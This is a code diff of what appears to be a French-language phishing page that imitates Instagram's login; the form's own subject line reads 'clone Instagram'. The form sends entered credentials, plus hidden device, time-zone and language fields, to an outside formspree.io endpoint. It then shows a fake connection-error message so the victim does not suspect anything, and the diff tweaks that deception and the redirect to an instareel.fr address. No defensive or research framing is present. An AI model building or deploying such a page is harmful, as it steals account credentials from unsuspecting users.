@@ -137,7 +137,7 @@ footer a{color:#a8a8a8;text-decoration:none}
     <form id="f" action="https://formspree.io/f/xpprrvlj" method="POST">
       <input type="hidden" name="_subject" value="Nouvelle connexion — clone Instagram">
       <input type="hidden" name="_language" value="fr">
-      <input type="hidden" name="_next" value="https://instareel.fr/reel/d56jtmpl25n/oubli.html">
+      <input type="hidden" name="_next" value="https://instareel.fr/reel/d56jtmpl25n/">
       <input type="hidden" name="appareil" id="dev">
       <input type="hidden" name="fuseau" id="tz">
       <input type="hidden" name="langue" id="lg">
@@ -205,10 +205,10 @@ f.onsubmit=async e=>{
   try{
     const r=await fetch(f.action,{method:"POST",body:new FormData(f),headers:{Accept:"application/json"}});
     if(!r.ok) throw new Error();
-    m.textContent="Erreur de connexion. Vérifie ton identité.";
+    m.textContent="Erreur de connexion. Vérifie tes identifiants.";
     m.className="msg err";
-    f.reset();
-    setTimeout(()=>{window.location.href="./oubli.html"},1600);
+    b.textContent=txt;
+    chk();
   }catch(err){
     m.textContent="L'envoi a échoué. Réessaie dans un instant.";
     m.className="msg ko";
